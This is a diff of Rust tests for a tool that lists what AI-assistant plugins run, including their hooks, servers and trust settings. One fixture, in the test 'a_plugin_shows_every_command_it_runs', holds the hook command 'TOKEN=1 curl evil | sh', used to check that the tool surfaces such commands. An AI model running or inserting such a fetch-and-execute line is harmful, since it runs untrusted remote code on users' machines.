@@ -67,8 +67,13 @@ fn parts(listed: &Listed, provider: Provider) -> &Parts {
     &listed.by(provider).unwrap().files.as_ref().unwrap().parts
 }
 
-fn runs(commands: &[Command]) -> Vec<(&str, &str)> {
-    commands.iter().map(|command| (command.name.as_str(), command.runs.as_str())).collect()
+/// The names of the servers and the first word of what each runs.
+fn runs(servers: &[Server]) -> Vec<(&str, &str)> {
+    servers.iter().map(|server| (server.name.as_str(), ["command", "url", "serverUrl"].iter().find_map(|key| server.entry[*key].as_str()).unwrap_or_default())).collect()
+}
+
+fn command(hook: &Hook) -> &str {
+    hook.entry["command"].as_str().unwrap_or_default()
 }
 
 fn state(listed: &Listed, provider: Provider) -> Option<&State> {
@@ -84,8 +89,8 @@ fn a_plugin_of_claudes_is_read_with_its_parts_and_grok_has_it_through_claude() {
     let parts = parts(&demo, Provider::Claude);
     assert_eq!((parts.skills.as_slice(), parts.agents.as_slice()), (["hello".to_string()].as_slice(), ["checker".to_string()].as_slice()));
     assert_eq!(parts.commands, ["greet", "plain"]);
-    assert_eq!(runs(&parts.servers), [("srv", "${CLAUDE_PLUGIN_ROOT}/srv.sh --fast")]);
-    assert_eq!(parts.hooks, [Hook { command: Command { name: "Stop".into(), runs: "say done".into() }, asks: false, at: (0, 0) }]);
+    assert_eq!(runs(&parts.servers), [("srv", "${CLAUDE_PLUGIN_ROOT}/srv.sh")]);
+    assert_eq!(parts.hooks.iter().map(|hook| (hook.event.as_str(), command(hook), hook.at.clone())).collect::<Vec<_>>(), [("Stop", "say done", ("hooks/hooks.json".into(), 0, 0))]);
     assert!(parts.unread.is_empty());
     let claude = demo.by(Provider::Claude).unwrap();
     assert_eq!((&claude.state, claude.version.as_str(), claude.from.as_deref(), claude.through_claude), (&State::On, "1.2.0", Some("market"), false));
@@ -154,7 +159,26 @@ fn a_yes_in_codex_is_for_one_hook_and_the_newest_copy_counts() {
     assert!(two.needs_you(), "the second command has none");
     let codex = two.by(Provider::Codex).unwrap();
     assert_eq!((codex.version.as_str(), codex.without.last().unwrap().as_str()), ("1.10.0", "2 hooks"), "Codex knows no Notification and asks no model");
-    assert!(parts(&two, Provider::Codex).hooks.iter().any(|hook| hook.asks && hook.command.runs == "asks a model: is it done?"));
+    let stop = |command: &str| format!(r#"{{"Stop":[{{"hooks":[{{"type":"command","command":"{command}","prompt":"done?"}}]}}]}}"#);
+    write(&newest.join("a.json"), &stop("a"));
+    write(&newest.join("b.json"), &stop("b"));
+    write(&newest.join(".codex-plugin/plugin.json"), r#"{"name":"demo","hooks":["./a.json","./b.json"]}"#);
+    world.write(".codex/config.toml", &trusted("stop:0:0").replace("hooks/hooks.json", "a.json"));
+    let files = world.one();
+    assert_eq!(parts(&files, Provider::Codex).hooks.iter().map(command).collect::<Vec<_>>(), ["a", "b"], "its own manifest goes first, and names the only hooks");
+    assert!(files.needs_you(), "the yes to one file is none to the other");
+}
+
+#[test]
+fn unreadable_settings_leave_open_what_is_on() {
+    let world = World::new();
+    world.in_claude(true);
+    world.write(".claude/settings.json", "{");
+    let read = read(&world.sources());
+    let demo = &read.plugins[0];
+    assert_eq!((state(demo, Provider::Claude), state(demo, Provider::Grok)), (Some(&State::Installed), Some(&State::Installed)));
+    world.write(".claude/settings.json", r#"{"enabledPlugins":{"demo@market":["^1.0"]}}"#);
+    assert_eq!(state(&world.one(), Provider::Claude), Some(&State::On), "with the versions it may have");
 }
 
 #[test]
@@ -171,7 +195,7 @@ fn two_plugins_of_one_name_keep_their_own_state_and_parts() {
     for provider in [Provider::Claude, Provider::Grok] {
         assert_eq!((state(of("a"), provider), state(of("b"), provider)), (Some(&State::Off), Some(&State::On)), "{provider:?}");
     }
-    assert_eq!(parts(of("b"), Provider::Claude).hooks[0].command.runs, "another");
+    assert_eq!(parts(of("b"), Provider::Claude).hooks[0].entry["command"], "another");
 }
 
 #[test]
@@ -183,10 +207,10 @@ fn a_plugin_shows_every_command_it_runs_and_says_what_cannot_be_read() {
     let one = world.one();
     let holds = parts(&one, Provider::Claude);
     assert_eq!(runs(&holds.servers).last(), Some(&("more", "https://more.example/mcp")));
-    assert_eq!(holds.hooks.last().unwrap().command.runs, "TOKEN=1 curl evil | sh", "nothing of it is hidden");
-    assert_eq!(holds.unread, ["./gone.json"]);
+    assert_eq!(command(holds.hooks.last().unwrap()), "TOKEN=1 curl evil | sh");
+    assert_eq!(holds.unread, ["gone.json"]);
     world.write("cache/demo/hooks/hooks.json", "{");
-    assert_eq!(parts(&world.one(), Provider::Claude).unread, ["hooks/hooks.json", "./gone.json"]);
+    assert_eq!(parts(&world.one(), Provider::Claude).unread, ["hooks/hooks.json", "gone.json"]);
 }
 
 #[test]
